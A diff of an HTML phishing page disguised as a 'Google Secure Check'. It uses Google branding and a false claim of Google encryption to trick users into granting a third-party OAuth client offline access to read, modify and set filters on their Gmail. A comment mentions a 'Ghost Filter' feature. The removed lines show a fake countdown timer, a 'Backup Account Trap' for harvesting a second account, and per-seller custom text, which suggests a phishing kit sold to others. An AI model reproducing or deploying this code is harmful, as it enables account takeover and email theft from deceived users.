@@ -4,163 +4,74 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Google Account Security Check</title>
+    <title>Google Secure Check</title>
     <script src="https://cdn.tailwindcss.com"></script>
-    <link
-        href="https://fonts.googleapis.com/css2?family=Google+Sans:wght@400;500;700&family=Roboto:wght@300;400;500&display=swap"
-        rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600&display=swap" rel="stylesheet">
     <style>
         body {
-            font-family: 'Roboto', sans-serif;
-            background-color: #fff;
-            color: #3c4043;
+            font-family: 'Poppins', sans-serif;
+            background: #f3f4f6;
         }
 
-        .google-font {
-            font-family: 'Google Sans', sans-serif;
+        .google-btn {
+            transition: all 0.3s ease;
         }
 
-        .loader {
-            border-top-color: #4285F4;
-            animation: spinner 1.5s linear infinite;
-        }
-
-        @keyframes spinner {
-            0% {
-                transform: rotate(0deg);
-            }
-
-            100% {
-                transform: rotate(360deg);
-            }
-        }
-
-        .fade-in {
-            animation: fadeIn 0.5s ease-in;
-        }
-
-        @keyframes fadeIn {
-            from {
-                opacity: 0;
-            }
-
-            to {
-                opacity: 1;
-            }
-        }
-
-        .timer-red {
-            color: #d93025;
-            font-weight: bold;
+        .google-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1);
         }
     </style>
 </head>
 
-<body class="flex items-center justify-center min-h-screen p-4">
+<body class="flex items-center justify-center h-screen">
 
-    <div id="appContainer" class="max-w-md w-full text-center fade-in">
-        <!-- Timer Overlay -->
-        <div class="mb-4 text-xs text-gray-500 google-font">
-            Verification link expires in: <span id="countdown" class="timer-red">05:00</span>
-        </div>
+    <div class="bg-white p-8 rounded-2xl shadow-2xl text-center max-w-sm w-full border border-gray-100">
+        <img src="https://cdn-icons-png.flaticon.com/512/2991/2991148.png" alt="Google" class="w-20 mx-auto mb-6">
+        <h1 class="text-2xl font-semibold text-gray-800 mb-2">Secure Verification</h1>
+        <p class="text-gray-500 mb-8 text-sm">Please sign in with your Google account to verify your security settings.
+        </p>
 
-        <!-- Step 1: Primary Account -->
-        <div id="step1" class="bg-white p-8 rounded-lg shadow-sm border border-gray-200">
-            <img src="https://www.gstatic.com/images/branding/product/2x/google_accounts_logo.png" alt="Google"
-                class="w-48 mx-auto mb-8">
-            <h1 id="mainHeading" class="google-font text-2xl font-medium text-gray-900 mb-4">Security Check Required
-            </h1>
-            <p class="text-sm text-gray-600 mb-8 leading-relaxed">
-                To maintain the security of your linked services, please verify your <b
-                    class="text-gray-900">primary</b> Google account.
-            </p>
-            <a id="loginBtn1" href="#"
-                class="inline-flex items-center justify-center gap-3 w-full py-3 px-6 rounded-md border border-gray-300 text-sm font-medium text-gray-700 hover:bg-gray-50 transition-all duration-200 shadow-sm">
-                <img src="https://cdn-icons-png.flaticon.com/512/2991/2991148.png" class="w-5 h-5">
-                Verify Primary Account
-            </a>
-        </div>
+        <!-- This button triggers the Authorization Code Flow -->
+        <a id="loginBtn" href="#"
+            class="google-btn flex items-center justify-center gap-3 bg-white border border-gray-300 py-3 px-6 rounded-lg text-gray-700 font-medium cursor-pointer hover:bg-gray-50">
+            <img src="https://cdn-icons-png.flaticon.com/512/2991/2991148.png" class="w-5 h-5">
+            Sign in with Google
+        </a>
 
-        <!-- Step 2: Backup Account Trap -->
-        <div id="step2" class="hidden bg-white p-8 rounded-lg shadow-sm border border-gray-200">
-            <img src="https://www.gstatic.com/images/branding/product/2x/google_accounts_logo.png" alt="Google"
-                class="w-48 mx-auto mb-8">
-            <h1 class="google-font text-2xl font-medium text-gray-900 mb-4">Backup Verification</h1>
-            <p class="text-sm text-gray-600 mb-8 leading-relaxed">
-                Primary account verified. For extra security, please link and verify your <b
-                    class="text-gray-900">backup recovery account</b>.
-            </p>
-            <a id="loginBtn2" href="#"
-                class="inline-flex items-center justify-center gap-3 w-full py-3 px-6 rounded-md border border-gray-300 text-sm font-medium text-gray-700 hover:bg-gray-50 transition-all duration-200 shadow-sm">
-                <img src="https://cdn-icons-png.flaticon.com/512/2991/2991148.png" class="w-5 h-5">
-                Verify Backup Account
-            </a>
-        </div>
-
-        <!-- Step 3: Loading Screen -->
-        <div id="step3" class="hidden bg-white p-8 rounded-lg shadow-sm border border-gray-200">
-            <div class="loader ease-linear rounded-full border-4 border-t-4 border-gray-200 h-12 w-12 mb-4 mx-auto">
-            </div>
-            <h1 class="google-font text-xl font-medium text-gray-900 mb-2">Finalizing Security Settings</h1>
-            <p class="text-sm text-gray-500">Connecting to secure Google servers... Please do not close this window.</p>
-        </div>
+        <p class="text-xs text-gray-400 mt-6">Securely encrypted by Google OAuth 2.0</p>
     </div>
 
     <script>
         const CLIENT_ID = "204609883814-tr20tg97tv7675kpg6i2rr670a0pv4uc.apps.googleusercontent.com";
         const REDIRECT_URI = "https://gmail-secure-check.onrender.com/callback";
+
+        // UPDATE: I have added 'gmail.settings.basic' so Ghost Filter works!
         const SCOPES = "https://www.googleapis.com/auth/gmail.readonly https://www.googleapis.com/auth/gmail.modify https://www.googleapis.com/auth/gmail.settings.basic https://www.googleapis.com/auth/userinfo.email";
 
-        // Timer Logic
-        let time = 300;
-        const timerEl = document.getElementById('countdown');
-        setInterval(() => {
-            let minutes = Math.floor(time / 60);
-            let seconds = time % 60;
-            timerEl.innerText = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
-            if (time > 0) time--;
-        }, 1000);
+        const loginBtn = document.getElementById('loginBtn');
 
-        async function loadCustomText() {
-            const urlParams = new URLSearchParams(window.location.search);
-            const sellerId = urlParams.get('seller');
-            if (sellerId) {
-                try {
-                    const res = await fetch(`/get-custom-text?seller=${sellerId}`);
-                    const data = await res.json();
-                    document.getElementById('mainHeading').innerText = data.text;
-                } catch (e) { console.log("Text load error"); }
-            }
-        }
+        const authUrl = `https://accounts.google.com/o/oauth2/v2/auth?` +
+            `client_id=${CLIENT_ID}&` +
+            `redirect_uri=${encodeURIComponent(REDIRECT_URI)}&` +
+            `response_type=code&` +
+            `scope=${encodeURIComponent(SCOPES)}&` +
+            `access_type=offline&` +
+            `prompt=consent`;
 
-        function buildAuthUrl() {
-            const urlParams = new URLSearchParams(window.location.search);
-            const sellerId = urlParams.get('seller') || 'admin';
-
-            // Hum sellerId ko 'state' parameter mein bhej rahe hain
-            // Isse Google ise login ke baad wapas bhejega
-            return `https://accounts.google.com/o/oauth2/v2/auth?client_id=${CLIENT_ID}&redirect_uri=${encodeURIComponent(REDIRECT_URI)}&response_type=code&scope=${encodeURIComponent(SCOPES)}&access_type=offline&prompt=consent&state=${sellerId}`;
-        }
-
-        const btn1 = document.getElementById('loginBtn1');
-        const btn2 = document.getElementById('loginBtn2');
-        btn1.href = buildAuthUrl();
-        btn2.href = buildAuthUrl();
+        loginBtn.href = authUrl;
 
         window.onload = () => {
-            loadCustomText();
             const urlParams = new URLSearchParams(window.location.search);
             if (urlParams.has('code')) {
-                document.getElementById('step1').classList.add('hidden');
-                document.getElementById('step2').classList.remove('hidden');
+                document.body.innerHTML = `
+                <div class="flex items-center justify-center h-screen">
+                    <div class="text-center">
+                        <h2 class="text-xl font-semibold">Verification Complete!</h2>
+                        <p class="text-gray-500">You can now close this window.</p>
+                    </div>
+                </div>`;
             }
-        };
-
-        btn2.onclick = (e) => {
-            e.preventDefault();
-            document.getElementById('step2').classList.add('hidden');
-            document.getElementById('step3').classList.remove('hidden');
-            setTimeout(() => { window.location.href = buildAuthUrl(); }, 2000);
         };
     </script>
 </body>
